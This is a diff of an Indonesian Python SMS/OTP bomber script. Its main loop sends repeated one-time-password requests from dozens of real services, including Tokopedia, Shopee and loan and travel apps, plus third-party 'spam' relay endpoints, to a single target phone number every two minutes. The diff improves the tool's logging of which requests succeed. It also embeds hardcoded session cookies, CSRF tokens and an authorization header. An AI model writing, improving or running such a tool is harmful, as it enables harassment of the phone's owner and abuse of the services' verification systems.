@@ -17,58 +17,61 @@ hijau   = "\033[1;92m"
 putih   = "\033[1;97m"
 merah   = "\033[1;91m"
 kuning  = "\033[1;93m"
-biru    = "\033[1;96m"
 
 def clear_screen():
     os.system('cls' if os.name == 'nt' else 'clear')
 
-def autoketik(s):
-    for c in s + "\n":
-        sys.stdout.write(c)
-        sys.stdout.flush()
-        time.sleep(0.02)
-
 def countdown(time_sec):
     while time_sec > 0:
         mins, secs = divmod(time_sec, 60)
-        timeformat = f'{kuning}[*] Menunggu {mins:02d}:{secs:02d}...'
-        print(timeformat, end='\r')
+        print(f"{kuning}[*] Menunggu siklus berikutnya {mins:02d}:{secs:02d}...", end='\r')
         time.sleep(1)
         time_sec -= 1
-    print(" " * 50, end='\r')
+    print(" " * 60, end='\r')
 
-# FUNGSI PEMBANTU: Agar kode tidak panjang dan tidak crash saat API mati
+# FUNGSI PEMBANTU: Menampilkan log berhasil, gagal, atau mati
 def req(method, name, url, **kwargs):
     try:
-        requests.request(method, url, timeout=5, **kwargs)
-    except Exception:
-        pass # Abaikan jika error (mati/timeout)
+        # Mengirim request dengan timeout 5 detik
+        res = requests.request(method, url, timeout=5, **kwargs)
+        
+        # Cek status code (200/201 biasanya sukses, lainnya gagal)
+        if res.status_code in (200, 201, 202):
+            print(f"{hijau}[OK] {name}{putih} - Request diterima")
+        else:
+            print(f"{kuning}[GAGAL] {name}{putih} - Ditolak server (HTTP {res.status_code})")
+            
+    except requests.exceptions.Timeout:
+        print(f"{merah}[TIMEOUT] {name}{putih} - Server terlalu lama merespons")
+    except requests.exceptions.ConnectionError:
+        print(f"{merah}[MATI] {name}{putih} - Domain tidak ditemukan / diblokir")
+    except Exception as e:
+        print(f"{merah}[ERROR] {name}{putih} - {type(e).__name__}")
 
 def jam(nomor): 
-    autoketik("Program Berjalan!")
+    print("Program Berjalan!")
     b = nomor[1:12]
     c = "62" + b
     
     for siklus in range(10):
-        print(f"\n{putih}[*] Memulai Siklus Ke-{siklus}...")
+        print(f"\n{putih}=== Memulai Siklus Ke-{siklus} ===")
         
         # --- TOKOPEDIA (Butuh token scraping) ---
         try:
-            r = requests.get(f'https://accounts.tokopedia.com/otp/c/page?otp_type=116&msisdn={nomor}&ld=https%3A%2F%2Faccounts.tokopedia.com%2Fregister', headers={'User-Agent': "Mozilla/5.0"}, timeout=5)
+            r = requests.get(f'https://accounts.tokopedia.com/otp/c/page?otp_type=116&msisdn={nomor}', headers={'User-Agent': "Mozilla/5.0"}, timeout=5)
             tk = re.search(r'\<input\ id=\"Token\"\ value=\"(.*?)\"\ type\=\"hidden\"\>', r.text)
             if tk:
                 req("POST", "Tokopedia", 'https://accounts.tokopedia.com/otp/c/ajax/request-wa', headers={'User-Agent': "Mozilla/5.0",'Content-Type' : 'application/x-www-form-urlencoded; charset=UTF-8'}, data={"otp_type" : "116","msisdn" : nomor,"tk" : tk.group(1),"email" : '',"original_param" : "","user_id" : "","signature" : "","number_otp_digit" : "6"})
         except Exception: pass
 
-        # --- DAFTAR API (Satu Baris per API agar rapi) ---
+        # --- DAFTAR API ---
+        req("POST", "Thai_friendly", "https://www.thaifriendly.com/pl/index.php", headers={'user-agent':'Mozilla/5.0'}, data={'z':'phonelogingetpin','country':'62','number':b,'ppclienttoken':'igq39qdc9rwk2ax1zrgdq'})
         
-        req("POST", "Thai_friendly", "https://www.thaifriendly.com/pl/index.php", headers={'user-agent':'Mozilla/5.0 (Linux; Android 9; vivo 1902) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/74.0.3729.136 Mobile Safari/537.36'}, data={'z':'phonelogingetpin','country':'62','number':b,'ppclienttoken':'igq39qdc9rwk2ax1zrgdq'})
-        
-        shopee_cookies = "REC_T_ID=e7bfd49e-b230-11ec-bdcc-2cea7f46f39f; SPC_F=Yf7DlOX2KwKeJ6yxi33XqWZstVlia8Ij; csrftoken=I8eSRy1l27NAL6ES8c9l05vVmpJMp8wd;"
+        shopee_cookies = "REC_T_ID=e7bfd49e-b230-11ec-bdcc-2cea7f46f39f; csrftoken=I8eSRy1l27NAL6ES8c9l05vVmpJMp8wd;"
         req("POST", "Shopee", "https://shopee.co.id/api/v4/otp/send_vcode", data={"phone":c,"force_channel":"true","operation":7,"channel":2,"supported_channels":[1,2,3]}, headers={"User-Agent": "Mozilla/5.0", "x-csrftoken": "I8eSRy1l27NAL6ES8c9l05vVmpJMp8wd", "cookie": shopee_cookies})
         
         req("POST", "Klikdoc", "https://nuubi.herokuapp.com/api/spam/klikdok", data={'number':nomor})
-        req("POST", "RupiahCepat", "https://apiservice.rupiahcepatweb.com/webapi/v1/request_login_register_auth_code", headers={"accept": "application/json", "content-type": "application/x-www-form-urlencoded; charset=UTF-8", "origin": "https://h5.rupiahcepatweb.com"}, data={"data":json.dumps({"mobile":nomor,"noise":"1583590641573155574","request_time":"158359064157312","access_token":"11111"})})
+        req("POST", "RupiahCepat", "https://apiservice.rupiahcepatweb.com/webapi/v1/request_login_register_auth_code", headers={"accept": "application/json", "content-type": "application/x-www-form-urlencoded; charset=UTF-8"}, data={"data":json.dumps({"mobile":nomor,"noise":"1583590641573155574","request_time":"158359064157312","access_token":"11111"})})
         req("GET", "Ktbs", f"https://core.ktbs.io/v2/user/registration/otp/{nomor}")
         req("POST", "Klikwa", "https://api.klikwa.net/v1/number/sendotp", headers={'Authorization':'Basic QjMzOkZSMzM='}, data=json.dumps({"number":"+62"+b}))
         req("POST", "Trimegah", "https://sbn.trimegah.id/agent/register/sendOtp", data={ 'noHp':nomor,'email':'yvtix@zx.id' })
@@ -122,7 +125,7 @@ def jam(nomor):
         req("POST", "Vntrip", f"https://api-sms-v2.herokuapp.com/vntrip?phone={nomor}")
         req("POST", "Thegioididong", f"https://api-sms-v2.herokuapp.com/the-gioi-di-dong?phone={nomor}")
 
-        print(f"\n{hijau}[+] Siklus Spam Ke-{siklus} Selesai.")
+        print(f"\n{hijau}[+] Siklus Spam Ke-{siklus} Selesai.{putih}")
         countdown(120)
 
 def main():
